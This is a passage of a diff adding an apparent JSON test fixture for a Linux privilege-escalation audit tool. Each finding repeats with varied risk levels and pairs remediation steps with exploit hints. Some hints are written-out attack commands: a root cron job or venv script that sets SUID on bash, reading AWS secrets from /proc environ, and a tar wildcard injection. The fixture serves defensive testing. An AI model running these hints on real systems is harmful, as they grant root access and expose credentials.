+      "remediation": "chmod 0644 /etc/systemd/system/ssh.service.d/override.conf",
+      "compliance_tag": "CIS-5.1.8",
+      "is_dangerous": true
+    },
+    {
+      "path": "/etc/systemd/system/ssh.service.d/override.conf",
+      "service_name": "ssh.service",
+      "type": "WritableDropIn",
+      "risk_level": "Critical",
+      "reason": "Writable systemd drop-in override",
+      "exploit_hint": "Add ExecStartPre=/bin/chmod +s /bin/bash",
+      "remediation": "chmod 0644 /etc/systemd/system/ssh.service.d/override.conf",
+      "compliance_tag": "CIS-5.1.8",
+      "is_dangerous": true
+    },
+    {
+      "path": "/etc/systemd/system/ssh.service.d/override.conf",
+      "service_name": "ssh.service",
+      "type": "WritableDropIn",
+      "risk_level": "",
+      "reason": "Writable systemd drop-in override",
+      "exploit_hint": "Add ExecStartPre=/bin/chmod +s /bin/bash",
+      "remediation": "chmod 0644 /etc/systemd/system/ssh.service.d/override.conf",
+      "compliance_tag": "CIS-5.1.8",
+      "is_dangerous": true
+    },
+    {
+      "path": "/etc/systemd/system/ssh.service.d/override.conf",
+      "service_name": "ssh.service",
+      "type": "WritableDropIn",
+      "risk_level": "unknown",
+      "reason": "Writable systemd drop-in override",
+      "exploit_hint": "Add ExecStartPre=/bin/chmod +s /bin/bash",
+      "remediation": "chmod 0644 /etc/systemd/system/ssh.service.d/override.conf",
+      "compliance_tag": "CIS-5.1.8",
+      "is_dangerous": true
+    }
+  ],
+  "subuid_results": [
+    {
+      "type": "subuid",
+      "target_user": "tester",
+      "start_id": 100000,
+      "count": 65536,
+      "risk_level": "MEDIUM",
+      "reason": "Subordinate UID range delegated to user",
+      "exploit_hint": "newuidmap",
+      "remediation": "Remove entry from /etc/subuid if unused",
+      "compliance_tag": "CIS-5.4.4",
+      "is_dangerous": true
+    },
+    {
+      "type": "subuid",
+      "target_user": "tester",
+      "start_id": 100000,
+      "count": 65536,
+      "risk_level": "high",
+      "reason": "Subordinate UID range delegated to user",
+      "exploit_hint": "newuidmap",
+      "remediation": "Remove entry from /etc/subuid if unused",
+      "compliance_tag": "CIS-5.4.4",
+      "is_dangerous": true
+    },
+    {
+      "type": "subuid",
+      "target_user": "tester",
+      "start_id": 100000,
+      "count": 65536,
+      "risk_level": "HIGH (confirmed)",
+      "reason": "Subordinate UID range delegated to user",
+      "exploit_hint": "newuidmap",
+      "remediation": "Remove entry from /etc/subuid if unused",
+      "compliance_tag": "CIS-5.4.4",
+      "is_dangerous": true
+    },
+    {
+      "type": "subuid",
+      "target_user": "tester",
+      "start_id": 100000,
+      "count": 65536,
+      "risk_level": "Critical",
+      "reason": "Subordinate UID range delegated to user",
+      "exploit_hint": "newuidmap",
+      "remediation": "Remove entry from /etc/subuid if unused",
+      "compliance_tag": "CIS-5.4.4",
+      "is_dangerous": true
+    },
+    {
+      "type": "subuid",
+      "target_user": "tester",
+      "start_id": 100000,
+      "count": 65536,
+      "risk_level": "",
+      "reason": "Subordinate UID range delegated to user",
+      "exploit_hint": "newuidmap",
+      "remediation": "Remove entry from /etc/subuid if unused",
+      "compliance_tag": "CIS-5.4.4",
+      "is_dangerous": true
+    },
+    {
+      "type": "subuid",
+      "target_user": "tester",
+      "start_id": 100000,
+      "count": 65536,
+      "risk_level": "unknown",
+      "reason": "Subordinate UID range delegated to user",
+      "exploit_hint": "newuidmap",
+      "remediation": "Remove entry from /etc/subuid if unused",
+      "compliance_tag": "CIS-5.4.4",
+      "is_dangerous": true
+    }
+  ],
+  "mount_results": [
+    {
+      "mount_point": "/dev/shm",
+      "fs_type": "tmpfs",
+      "options": "rw,relatime",
+      "missing_flag": "noexec,nosuid",
+      "risk_level": "HIGH",
+      "reason": "/dev/shm mounted without noexec/nosuid",
+      "exploit_hint": "cp /bin/sh /dev/shm/sh",
+      "remediation": "mount -o remount,noexec,nosuid /dev/shm",
+      "compliance_tag": "CIS-1.1.8",
+      "is_dangerous": true
+    },
+    {
+      "mount_point": "/dev/shm",
+      "fs_type": "tmpfs",
+      "options": "rw,relatime",
+      "missing_flag": "noexec,nosuid",
+      "risk_level": "high",
+      "reason": "/dev/shm mounted without noexec/nosuid",
+      "exploit_hint": "cp /bin/sh /dev/shm/sh",
+      "remediation": "mount -o remount,noexec,nosuid /dev/shm",
+      "compliance_tag": "CIS-1.1.8",
+      "is_dangerous": true
+    },
+    {
+      "mount_point": "/dev/shm",
+      "fs_type": "tmpfs",
+      "options": "rw,relatime",
+      "missing_flag": "noexec,nosuid",
+      "risk_level": "HIGH (confirmed)",
+      "reason": "/dev/shm mounted without noexec/nosuid",
+      "exploit_hint": "cp /bin/sh /dev/shm/sh",
+      "remediation": "mount -o remount,noexec,nosuid /dev/shm",
+      "compliance_tag": "CIS-1.1.8",
+      "is_dangerous": true
+    },
+    {
+      "mount_point": "/dev/shm",
+      "fs_type": "tmpfs",
+      "options": "rw,relatime",
+      "missing_flag": "noexec,nosuid",
+      "risk_level": "Critical",
+      "reason": "/dev/shm mounted without noexec/nosuid",
+      "exploit_hint": "cp /bin/sh /dev/shm/sh",
+      "remediation": "mount -o remount,noexec,nosuid /dev/shm",
+      "compliance_tag": "CIS-1.1.8",
+      "is_dangerous": true
+    },
+    {
+      "mount_point": "/dev/shm",
+      "fs_type": "tmpfs",
+      "options": "rw,relatime",
+      "missing_flag": "noexec,nosuid",
+      "risk_level": "",
+      "reason": "/dev/shm mounted without noexec/nosuid",
+      "exploit_hint": "cp /bin/sh /dev/shm/sh",
+      "remediation": "mount -o remount,noexec,nosuid /dev/shm",
+      "compliance_tag": "CIS-1.1.8",
+      "is_dangerous": true
+    },
+    {
+      "mount_point": "/dev/shm",
+      "fs_type": "tmpfs",
+      "options": "rw,relatime",
+      "missing_flag": "noexec,nosuid",
+      "risk_level": "unknown",
+      "reason": "/dev/shm mounted without noexec/nosuid",
+      "exploit_hint": "cp /bin/sh /dev/shm/sh",
+      "remediation": "mount -o remount,noexec,nosuid /dev/shm",
+      "compliance_tag": "CIS-1.1.8",
+      "is_dangerous": true
+    }
+  ],
+  "elf_rpath_results": [
+    {
+      "path": "/usr/local/bin/custom_suid",
+      "tag_type": "RPATH",
+      "value": "/tmp/lib",
+      "risk_level": "CRITICAL",
+      "reason": "Writable RPATH on SUID binary",
+      "exploit_hint": "gcc -shared -o /tmp/lib/libc.so",
+      "remediation": "chrpath -d /usr/local/bin/custom_suid",
+      "compliance_tag": "CIS-1.5.3",
+      "is_dangerous": true
+    },
+    {
+      "path": "/usr/local/bin/custom_suid",
+      "tag_type": "RPATH",
+      "value": "/tmp/lib",
+      "risk_level": "high",
+      "reason": "Writable RPATH on SUID binary",
+      "exploit_hint": "gcc -shared -o /tmp/lib/libc.so",
+      "remediation": "chrpath -d /usr/local/bin/custom_suid",
+      "compliance_tag": "CIS-1.5.3",
+      "is_dangerous": true
+    },
+    {
+      "path": "/usr/local/bin/custom_suid",
+      "tag_type": "RPATH",
+      "value": "/tmp/lib",
+      "risk_level": "HIGH (confirmed)",
+      "reason": "Writable RPATH on SUID binary",
+      "exploit_hint": "gcc -shared -o /tmp/lib/libc.so",
+      "remediation": "chrpath -d /usr/local/bin/custom_suid",
+      "compliance_tag": "CIS-1.5.3",
+      "is_dangerous": true
+    },
+    {
+      "path": "/usr/local/bin/custom_suid",
+      "tag_type": "RPATH",
+      "value": "/tmp/lib",
+      "risk_level": "Critical",
+      "reason": "Writable RPATH on SUID binary",
+      "exploit_hint": "gcc -shared -o /tmp/lib/libc.so",
+      "remediation": "chrpath -d /usr/local/bin/custom_suid",
+      "compliance_tag": "CIS-1.5.3",
+      "is_dangerous": true
+    },
+    {
+      "path": "/usr/local/bin/custom_suid",
+      "tag_type": "RPATH",
+      "value": "/tmp/lib",
+      "risk_level": "",
+      "reason": "Writable RPATH on SUID binary",
+      "exploit_hint": "gcc -shared -o /tmp/lib/libc.so",
+      "remediation": "chrpath -d /usr/local/bin/custom_suid",
+      "compliance_tag": "CIS-1.5.3",
+      "is_dangerous": true
+    },
+    {
+      "path": "/usr/local/bin/custom_suid",
+      "tag_type": "RPATH",
+      "value": "/tmp/lib",
+      "risk_level": "unknown",
+      "reason": "Writable RPATH on SUID binary",
+      "exploit_hint": "gcc -shared -o /tmp/lib/libc.so",
+      "remediation": "chrpath -d /usr/local/bin/custom_suid",
+      "compliance_tag": "CIS-1.5.3",
+      "is_dangerous": true
+    }
+  ],
+  "auditd_results": [
+    {
+      "daemon_name": "auditd",
+      "status": "inactive",
+      "rule_count": 0,
+      "risk_level": "MEDIUM",
+      "reason": "Auditd daemon is inactive with zero rules loaded",
+      "exploit_hint": "Unmonitored execution",
+      "remediation": "systemctl enable --now auditd",
+      "compliance_tag": "CIS-4.1.1",
+      "is_dangerous": true
+    },
+    {
+      "daemon_name": "auditd",
+      "status": "inactive",
+      "rule_count": 0,
+      "risk_level": "high",
+      "reason": "Auditd daemon is inactive with zero rules loaded",
+      "exploit_hint": "Unmonitored execution",
+      "remediation": "systemctl enable --now auditd",
+      "compliance_tag": "CIS-4.1.1",
+      "is_dangerous": true
+    },
+    {
+      "daemon_name": "auditd",
+      "status": "inactive",
+      "rule_count": 0,
+      "risk_level": "HIGH (confirmed)",
+      "reason": "Auditd daemon is inactive with zero rules loaded",
+      "exploit_hint": "Unmonitored execution",
+      "remediation": "systemctl enable --now auditd",
+      "compliance_tag": "CIS-4.1.1",
+      "is_dangerous": true
+    },
+    {
+      "daemon_name": "auditd",
+      "status": "inactive",
+      "rule_count": 0,
+      "risk_level": "Critical",
+      "reason": "Auditd daemon is inactive with zero rules loaded",
+      "exploit_hint": "Unmonitored execution",
+      "remediation": "systemctl enable --now auditd",
+      "compliance_tag": "CIS-4.1.1",
+      "is_dangerous": true
+    },
+    {
+      "daemon_name": "auditd",
+      "status": "inactive",
+      "rule_count": 0,
+      "risk_level": "",
+      "reason": "Auditd daemon is inactive with zero rules loaded",
+      "exploit_hint": "Unmonitored execution",
+      "remediation": "systemctl enable --now auditd",
+      "compliance_tag": "CIS-4.1.1",
+      "is_dangerous": true
+    },
+    {
+      "daemon_name": "auditd",
+      "status": "inactive",
+      "rule_count": 0,
+      "risk_level": "unknown",
+      "reason": "Auditd daemon is inactive with zero rules loaded",
+      "exploit_hint": "Unmonitored execution",
+      "remediation": "systemctl enable --now auditd",
+      "compliance_tag": "CIS-4.1.1",
+      "is_dangerous": true
+    }
+  ],
+  "udev_results": [
+    {
+      "path": "/usr/local/bin/usb-hook.sh",
+      "rule_file": "/etc/udev/rules.d/99-usb.rules",
+      "directive": "RUN+=\"/usr/local/bin/usb-hook.sh\"",
+      "risk_level": "CRITICAL",
+      "reason": "Udev RUN target is writable",
+      "exploit_hint": "udevadm trigger",
+      "remediation": "chmod 0755 /usr/local/bin/usb-hook.sh",
+      "compliance_tag": "CIS-1.1.22",
+      "is_dangerous": true
+    },
+    {
+      "path": "/usr/local/bin/usb-hook.sh",
+      "rule_file": "/etc/udev/rules.d/99-usb.rules",
+      "directive": "RUN+=\"/usr/local/bin/usb-hook.sh\"",
+      "risk_level": "high",
+      "reason": "Udev RUN target is writable",
+      "exploit_hint": "udevadm trigger",
+      "remediation": "chmod 0755 /usr/local/bin/usb-hook.sh",
+      "compliance_tag": "CIS-1.1.22",
+      "is_dangerous": true
+    },
+    {
+      "path": "/usr/local/bin/usb-hook.sh",
+      "rule_file": "/etc/udev/rules.d/99-usb.rules",
+      "directive": "RUN+=\"/usr/local/bin/usb-hook.sh\"",
+      "risk_level": "HIGH (confirmed)",
+      "reason": "Udev RUN target is writable",
+      "exploit_hint": "udevadm trigger",
+      "remediation": "chmod 0755 /usr/local/bin/usb-hook.sh",
+      "compliance_tag": "CIS-1.1.22",
+      "is_dangerous": true
+    },
+    {
+      "path": "/usr/local/bin/usb-hook.sh",
+      "rule_file": "/etc/udev/rules.d/99-usb.rules",
+      "directive": "RUN+=\"/usr/local/bin/usb-hook.sh\"",
+      "risk_level": "Critical",
+      "reason": "Udev RUN target is writable",
+      "exploit_hint": "udevadm trigger",
+      "remediation": "chmod 0755 /usr/local/bin/usb-hook.sh",
+      "compliance_tag": "CIS-1.1.22",
+      "is_dangerous": true
+    },
+    {
+      "path": "/usr/local/bin/usb-hook.sh",
+      "rule_file": "/etc/udev/rules.d/99-usb.rules",
+      "directive": "RUN+=\"/usr/local/bin/usb-hook.sh\"",
+      "risk_level": "",
+      "reason": "Udev RUN target is writable",
+      "exploit_hint": "udevadm trigger",
+      "remediation": "chmod 0755 /usr/local/bin/usb-hook.sh",
+      "compliance_tag": "CIS-1.1.22",
+      "is_dangerous": true
+    },
+    {
+      "path": "/usr/local/bin/usb-hook.sh",
+      "rule_file": "/etc/udev/rules.d/99-usb.rules",
+      "directive": "RUN+=\"/usr/local/bin/usb-hook.sh\"",
+      "risk_level": "unknown",
+      "reason": "Udev RUN target is writable",
+      "exploit_hint": "udevadm trigger",
+      "remediation": "chmod 0755 /usr/local/bin/usb-hook.sh",
+      "compliance_tag": "CIS-1.1.22",
+      "is_dangerous": true
+    }
+  ],
+  "cron_dir_results": [
+    {
+      "path": "/etc/cron.d",
+      "risk_level": "CRITICAL",
+      "reason": "Cron directory is writable by current user",
+      "exploit_hint": "echo '* * * * * root chmod +s /bin/bash' \u003e /etc/cron.d/pwn",
+      "remediation": "chmod 0755 /etc/cron.d",
+      "compliance_tag": "CIS-5.1.3",
+      "is_dangerous": true
+    },
+    {
+      "path": "/etc/cron.d",
+      "risk_level": "high",
+      "reason": "Cron directory is writable by current user",
+      "exploit_hint": "echo '* * * * * root chmod +s /bin/bash' \u003e /etc/cron.d/pwn",
+      "remediation": "chmod 0755 /etc/cron.d",
+      "compliance_tag": "CIS-5.1.3",
+      "is_dangerous": true
+    },
+    {
+      "path": "/etc/cron.d",
+      "risk_level": "HIGH (confirmed)",
+      "reason": "Cron directory is writable by current user",
+      "exploit_hint": "echo '* * * * * root chmod +s /bin/bash' \u003e /etc/cron.d/pwn",
+      "remediation": "chmod 0755 /etc/cron.d",
+      "compliance_tag": "CIS-5.1.3",
+      "is_dangerous": true
+    },
+    {
+      "path": "/etc/cron.d",
+      "risk_level": "Critical",
+      "reason": "Cron directory is writable by current user",
+      "exploit_hint": "echo '* * * * * root chmod +s /bin/bash' \u003e /etc/cron.d/pwn",
+      "remediation": "chmod 0755 /etc/cron.d",
+      "compliance_tag": "CIS-5.1.3",
+      "is_dangerous": true
+    },
+    {
+      "path": "/etc/cron.d",
+      "risk_level": "",
+      "reason": "Cron directory is writable by current user",
+      "exploit_hint": "echo '* * * * * root chmod +s /bin/bash' \u003e /etc/cron.d/pwn",
+      "remediation": "chmod 0755 /etc/cron.d",
+      "compliance_tag": "CIS-5.1.3",
+      "is_dangerous": true
+    },
+    {
+      "path": "/etc/cron.d",
+      "risk_level": "unknown",
+      "reason": "Cron directory is writable by current user",
+      "exploit_hint": "echo '* * * * * root chmod +s /bin/bash' \u003e /etc/cron.d/pwn",
+      "remediation": "chmod 0755 /etc/cron.d",
+      "compliance_tag": "CIS-5.1.3",
+      "is_dangerous": true
+    }
+  ],
+  "proc_env_results": [
+    {
+      "pid": 1042,
+      "process_name": "backup.sh",
+      "key": "AWS_SECRET_ACCESS_KEY",
+      "value_sample": "AKIA...99",
+      "risk_level": "CRITICAL",
+      "reason": "Secret exposed in /proc/1042/environ",
+      "exploit_hint": "strings /proc/1042/environ",
+      "remediation": "Pass secrets via files with 0400 mode",
+      "compliance_tag": "CIS-6.2.10",
+      "is_dangerous": true
+    },
+    {
+      "pid": 1042,
+      "process_name": "backup.sh",
+      "key": "AWS_SECRET_ACCESS_KEY",
+      "value_sample": "AKIA...99",
+      "risk_level": "high",
+      "reason": "Secret exposed in /proc/1042/environ",
+      "exploit_hint": "strings /proc/1042/environ",
+      "remediation": "Pass secrets via files with 0400 mode",
+      "compliance_tag": "CIS-6.2.10",
+      "is_dangerous": true
+    },
+    {
+      "pid": 1042,
+      "process_name": "backup.sh",
+      "key": "AWS_SECRET_ACCESS_KEY",
+      "value_sample": "AKIA...99",
+      "risk_level": "HIGH (confirmed)",
+      "reason": "Secret exposed in /proc/1042/environ",
+      "exploit_hint": "strings /proc/1042/environ",
+      "remediation": "Pass secrets via files with 0400 mode",
+      "compliance_tag": "CIS-6.2.10",
+      "is_dangerous": true
+    },
+    {
+      "pid": 1042,
+      "process_name": "backup.sh",
+      "key": "AWS_SECRET_ACCESS_KEY",
+      "value_sample": "AKIA...99",
+      "risk_level": "Critical",
+      "reason": "Secret exposed in /proc/1042/environ",
+      "exploit_hint": "strings /proc/1042/environ",
+      "remediation": "Pass secrets via files with 0400 mode",
+      "compliance_tag": "CIS-6.2.10",
+      "is_dangerous": true
+    },
+    {
+      "pid": 1042,
+      "process_name": "backup.sh",
+      "key": "AWS_SECRET_ACCESS_KEY",
+      "value_sample": "AKIA...99",
+      "risk_level": "",
+      "reason": "Secret exposed in /proc/1042/environ",
+      "exploit_hint": "strings /proc/1042/environ",
+      "remediation": "Pass secrets via files with 0400 mode",
+      "compliance_tag": "CIS-6.2.10",
+      "is_dangerous": true
+    },
+    {
+      "pid": 1042,
+      "process_name": "backup.sh",
+      "key": "AWS_SECRET_ACCESS_KEY",
+      "value_sample": "AKIA...99",
+      "risk_level": "unknown",
+      "reason": "Secret exposed in /proc/1042/environ",
+      "exploit_hint": "strings /proc/1042/environ",
+      "remediation": "Pass secrets via files with 0400 mode",
+      "compliance_tag": "CIS-6.2.10",
+      "is_dangerous": true
+    }
+  ],
+  "ld_nss_results": [
+    {
+      "path": "/etc/ld.so.conf.d/custom.conf",
+      "risk_level": "CRITICAL",
+      "reason": "Writable dynamic linker search path",
+      "exploit_hint": "ldconfig",
+      "remediation": "chmod 0755 /usr/local/custom/lib",
+      "compliance_tag": "CIS-1.5.3",
+      "is_dangerous": true
+    },
+    {
+      "path": "/etc/ld.so.conf.d/custom.conf",
+      "risk_level": "high",
+      "reason": "Writable dynamic linker search path",
+      "exploit_hint": "ldconfig",
+      "remediation": "chmod 0755 /usr/local/custom/lib",
+      "compliance_tag": "CIS-1.5.3",
+      "is_dangerous": true
+    },
+    {
+      "path": "/etc/ld.so.conf.d/custom.conf",
+      "risk_level": "HIGH (confirmed)",
+      "reason": "Writable dynamic linker search path",
+      "exploit_hint": "ldconfig",
+      "remediation": "chmod 0755 /usr/local/custom/lib",
+      "compliance_tag": "CIS-1.5.3",
+      "is_dangerous": true
+    },
+    {
+      "path": "/etc/ld.so.conf.d/custom.conf",
+      "risk_level": "Critical",
+      "reason": "Writable dynamic linker search path",
+      "exploit_hint": "ldconfig",
+      "remediation": "chmod 0755 /usr/local/custom/lib",
+      "compliance_tag": "CIS-1.5.3",
+      "is_dangerous": true
+    },
+    {
+      "path": "/etc/ld.so.conf.d/custom.conf",
+      "risk_level": "",
+      "reason": "Writable dynamic linker search path",
+      "exploit_hint": "ldconfig",
+      "remediation": "chmod 0755 /usr/local/custom/lib",
+      "compliance_tag": "CIS-1.5.3",
+      "is_dangerous": true
+    },
+    {
+      "path": "/etc/ld.so.conf.d/custom.conf",
+      "risk_level": "unknown",
+      "reason": "Writable dynamic linker search path",
+      "exploit_hint": "ldconfig",
+      "remediation": "chmod 0755 /usr/local/custom/lib",
+      "compliance_tag": "CIS-1.5.3",
+      "is_dangerous": true
+    }
+  ],
+  "modprobe_results": [
+    {
+      "path": "/etc/modprobe.d/custom.conf",
+      "directive": "install dummy /tmp/pwn.sh",
+      "risk_level": "CRITICAL",
+      "reason": "Modprobe install hook executes writable script",
+      "exploit_hint": "modprobe dummy",
+      "remediation": "chmod 0644 /etc/modprobe.d/custom.conf",
+      "compliance_tag": "CIS-1.1.1",
+      "is_dangerous": true
+    },
+    {
+      "path": "/etc/modprobe.d/custom.conf",
+      "directive": "install dummy /tmp/pwn.sh",
+      "risk_level": "high",
+      "reason": "Modprobe install hook executes writable script",
+      "exploit_hint": "modprobe dummy",
+      "remediation": "chmod 0644 /etc/modprobe.d/custom.conf",
+      "compliance_tag": "CIS-1.1.1",
+      "is_dangerous": true
+    },
+    {
+      "path": "/etc/modprobe.d/custom.conf",
+      "directive": "install dummy /tmp/pwn.sh",
+      "risk_level": "HIGH (confirmed)",
+      "reason": "Modprobe install hook executes writable script",
+      "exploit_hint": "modprobe dummy",
+      "remediation": "chmod 0644 /etc/modprobe.d/custom.conf",
+      "compliance_tag": "CIS-1.1.1",
+      "is_dangerous": true
+    },
+    {
+      "path": "/etc/modprobe.d/custom.conf",
+      "directive": "install dummy /tmp/pwn.sh",
+      "risk_level": "Critical",
+      "reason": "Modprobe install hook executes writable script",
+      "exploit_hint": "modprobe dummy",
+      "remediation": "chmod 0644 /etc/modprobe.d/custom.conf",
+      "compliance_tag": "CIS-1.1.1",
+      "is_dangerous": true
+    },
+    {
+      "path": "/etc/modprobe.d/custom.conf",
+      "directive": "install dummy /tmp/pwn.sh",
+      "risk_level": "",
+      "reason": "Modprobe install hook executes writable script",
+      "exploit_hint": "modprobe dummy",
+      "remediation": "chmod 0644 /etc/modprobe.d/custom.conf",
+      "compliance_tag": "CIS-1.1.1",
+      "is_dangerous": true
+    },
+    {
+      "path": "/etc/modprobe.d/custom.conf",
+      "directive": "install dummy /tmp/pwn.sh",
+      "risk_level": "unknown",
+      "reason": "Modprobe install hook executes writable script",
+      "exploit_hint": "modprobe dummy",
+      "remediation": "chmod 0644 /etc/modprobe.d/custom.conf",
+      "compliance_tag": "CIS-1.1.1",
+      "is_dangerous": true
+    }
+  ],
+  "cloud_meta_results": [
+    {
+      "provider": "Kubernetes",
+      "path": "/var/run/secrets/kubernetes.io/serviceaccount/token",
+      "risk_level": "CRITICAL",
+      "reason": "Readable Kubernetes service account token",
+      "token_snippet": "eyJhbGciOiJSUzI1NiIs...",
+      "exploit_hint": "kubectl --token=$(cat token) auth can-i --list",
+      "remediation": "Set automountServiceAccountToken: false",
+      "compliance_tag": "CIS-K8S-5.1.6",
+      "is_dangerous": true
+    },
+    {
+      "provider": "Kubernetes",
+      "path": "/var/run/secrets/kubernetes.io/serviceaccount/token",
+      "risk_level": "high",
+      "reason": "Readable Kubernetes service account token",
+      "token_snippet": "eyJhbGciOiJSUzI1NiIs...",
+      "exploit_hint": "kubectl --token=$(cat token) auth can-i --list",
+      "remediation": "Set automountServiceAccountToken: false",
+      "compliance_tag": "CIS-K8S-5.1.6",
+      "is_dangerous": true
+    },
+    {
+      "provider": "Kubernetes",
+      "path": "/var/run/secrets/kubernetes.io/serviceaccount/token",
+      "risk_level": "HIGH (confirmed)",
+      "reason": "Readable Kubernetes service account token",
+      "token_snippet": "eyJhbGciOiJSUzI1NiIs...",
+      "exploit_hint": "kubectl --token=$(cat token) auth can-i --list",
+      "remediation": "Set automountServiceAccountToken: false",
+      "compliance_tag": "CIS-K8S-5.1.6",
+      "is_dangerous": true
+    },
+    {
+      "provider": "Kubernetes",
+      "path": "/var/run/secrets/kubernetes.io/serviceaccount/token",
+      "risk_level": "Critical",
+      "reason": "Readable Kubernetes service account token",
+      "token_snippet": "eyJhbGciOiJSUzI1NiIs...",
+      "exploit_hint": "kubectl --token=$(cat token) auth can-i --list",
+      "remediation": "Set automountServiceAccountToken: false",
+      "compliance_tag": "CIS-K8S-5.1.6",
+      "is_dangerous": true
+    },
+    {
+      "provider": "Kubernetes",
+      "path": "/var/run/secrets/kubernetes.io/serviceaccount/token",
+      "risk_level": "",
+      "reason": "Readable Kubernetes service account token",
+      "token_snippet": "eyJhbGciOiJSUzI1NiIs...",
+      "exploit_hint": "kubectl --token=$(cat token) auth can-i --list",
+      "remediation": "Set automountServiceAccountToken: false",
+      "compliance_tag": "CIS-K8S-5.1.6",
+      "is_dangerous": true
+    },
+    {
+      "provider": "Kubernetes",
+      "path": "/var/run/secrets/kubernetes.io/serviceaccount/token",
+      "risk_level": "unknown",
+      "reason": "Readable Kubernetes service account token",
+      "token_snippet": "eyJhbGciOiJSUzI1NiIs...",
+      "exploit_hint": "kubectl --token=$(cat token) auth can-i --list",
+      "remediation": "Set automountServiceAccountToken: false",
+      "compliance_tag": "CIS-K8S-5.1.6",
+      "is_dangerous": true
+    }
+  ],
+  "venv_wrap_results": [
+    {
+      "path": "/opt/venv/bin/activate",
+      "target_type": "VirtualEnv",
+      "risk_level": "HIGH",
+      "reason": "Writable virtualenv activation script used by root",
+      "exploit_hint": "echo 'chmod +s /bin/bash' \u003e\u003e /opt/venv/bin/activate",
+      "remediation": "chown -R root:root /opt/venv",
+      "compliance_tag": "CIS-6.1.10",
+      "is_dangerous": true
+    },
+    {
+      "path": "/opt/venv/bin/activate",
+      "target_type": "VirtualEnv",
+      "risk_level": "high",
+      "reason": "Writable virtualenv activation script used by root",
+      "exploit_hint": "echo 'chmod +s /bin/bash' \u003e\u003e /opt/venv/bin/activate",
+      "remediation": "chown -R root:root /opt/venv",
+      "compliance_tag": "CIS-6.1.10",
+      "is_dangerous": true
+    },
+    {
+      "path": "/opt/venv/bin/activate",
+      "target_type": "VirtualEnv",
+      "risk_level": "HIGH (confirmed)",
+      "reason": "Writable virtualenv activation script used by root",
+      "exploit_hint": "echo 'chmod +s /bin/bash' \u003e\u003e /opt/venv/bin/activate",
+      "remediation": "chown -R root:root /opt/venv",
+      "compliance_tag": "CIS-6.1.10",
+      "is_dangerous": true
+    },
+    {
+      "path": "/opt/venv/bin/activate",
+      "target_type": "VirtualEnv",
+      "risk_level": "Critical",
+      "reason": "Writable virtualenv activation script used by root",
+      "exploit_hint": "echo 'chmod +s /bin/bash' \u003e\u003e /opt/venv/bin/activate",
+      "remediation": "chown -R root:root /opt/venv",
+      "compliance_tag": "CIS-6.1.10",
+      "is_dangerous": true
+    },
+    {
+      "path": "/opt/venv/bin/activate",
+      "target_type": "VirtualEnv",
+      "risk_level": "",
+      "reason": "Writable virtualenv activation script used by root",
+      "exploit_hint": "echo 'chmod +s /bin/bash' \u003e\u003e /opt/venv/bin/activate",
+      "remediation": "chown -R root:root /opt/venv",
+      "compliance_tag": "CIS-6.1.10",
+      "is_dangerous": true
+    },
+    {
+      "path": "/opt/venv/bin/activate",
+      "target_type": "VirtualEnv",
+      "risk_level": "unknown",
+      "reason": "Writable virtualenv activation script used by root",
+      "exploit_hint": "echo 'chmod +s /bin/bash' \u003e\u003e /opt/venv/bin/activate",
+      "remediation": "chown -R root:root /opt/venv",
+      "compliance_tag": "CIS-6.1.10",
+      "is_dangerous": true
+    }
+  ],
+  "sudo_tokens": [
+    {
+      "vector": "PtraceTTY",
+      "path": "/run/sudo/ts/tester",
+      "risk_level": "CRITICAL",
+      "is_dangerous": true,
+      "reason": "Active sudo timestamp ticket with ptrace_scope=0",
+      "exploit_hint": "sudo_inject",
+      "remediation": "Set timestamp_timeout=0 and ptrace_scope=1",
+      "compliance_tag": "CIS-5.3.6"
+    },
+    {
+      "vector": "PtraceTTY",
+      "path": "/run/sudo/ts/tester",
+      "risk_level": "high",
+      "is_dangerous": true,
+      "reason": "Active sudo timestamp ticket with ptrace_scope=0",
+      "exploit_hint": "sudo_inject",
+      "remediation": "Set timestamp_timeout=0 and ptrace_scope=1",
+      "compliance_tag": "CIS-5.3.6"
+    },
+    {
+      "vector": "PtraceTTY",
+      "path": "/run/sudo/ts/tester",
+      "risk_level": "HIGH (confirmed)",
+      "is_dangerous": true,
+      "reason": "Active sudo timestamp ticket with ptrace_scope=0",
+      "exploit_hint": "sudo_inject",
+      "remediation": "Set timestamp_timeout=0 and ptrace_scope=1",
+      "compliance_tag": "CIS-5.3.6"
+    },
+    {
+      "vector": "PtraceTTY",
+      "path": "/run/sudo/ts/tester",
+      "risk_level": "Critical",
+      "is_dangerous": true,
+      "reason": "Active sudo timestamp ticket with ptrace_scope=0",
+      "exploit_hint": "sudo_inject",
+      "remediation": "Set timestamp_timeout=0 and ptrace_scope=1",
+      "compliance_tag": "CIS-5.3.6"
+    },
+    {
+      "vector": "PtraceTTY",
+      "path": "/run/sudo/ts/tester",
+      "risk_level": "",
+      "is_dangerous": true,
+      "reason": "Active sudo timestamp ticket with ptrace_scope=0",
+      "exploit_hint": "sudo_inject",
+      "remediation": "Set timestamp_timeout=0 and ptrace_scope=1",
+      "compliance_tag": "CIS-5.3.6"
+    },
+    {
+      "vector": "PtraceTTY",
+      "path": "/run/sudo/ts/tester",
+      "risk_level": "unknown",
+      "is_dangerous": true,
+      "reason": "Active sudo timestamp ticket with ptrace_scope=0",
+      "exploit_hint": "sudo_inject",
+      "remediation": "Set timestamp_timeout=0 and ptrace_scope=1",
+      "compliance_tag": "CIS-5.3.6"
+    }
+  ],
+  "wildcards": [
+    {
+      "source_file": "/etc/crontab",
+      "script_path": "/usr/local/bin/archive.sh",
+      "command": "tar czf /tmp/b.tgz *",
+      "vulnerable_cmd": "tar",
+      "working_dir": "/var/backups",
+      "risk_level": "CRITICAL",
+      "is_writable_dir": true,
+      "reason": "Unquoted tar wildcard in writable directory",
+      "exploit_hint": "touch '/var/backups/--checkpoint=1'",
+      "remediation": "Use './*' in tar command",
+      "compliance_tag": "CIS-5.1.8",
+      "is_dangerous": true
+    },
+    {
+      "source_file": "/etc/crontab",
+      "script_path": "/usr/local/bin/archive.sh",
+      "command": "tar czf /tmp/b.tgz *",
+      "vulnerable_cmd": "tar",
+      "working_dir": "/var/backups",
+      "risk_level": "high",
+      "is_writable_dir": true,
+      "reason": "Unquoted tar wildcard in writable directory",
+      "exploit_hint": "touch '/var/backups/--checkpoint=1'",
+      "remediation": "Use './*' in tar command",
+      "compliance_tag": "CIS-5.1.8",
+      "is_dangerous": true
+    },
+    {
+      "source_file": "/etc/crontab",
+      "script_path": "/usr/local/bin/archive.sh",
+      "command": "tar czf /tmp/b.tgz *",
+      "vulnerable_cmd": "tar",
+      "working_dir": "/var/backups",
+      "risk_level": "HIGH (confirmed)",
+      "is_writable_dir": true,
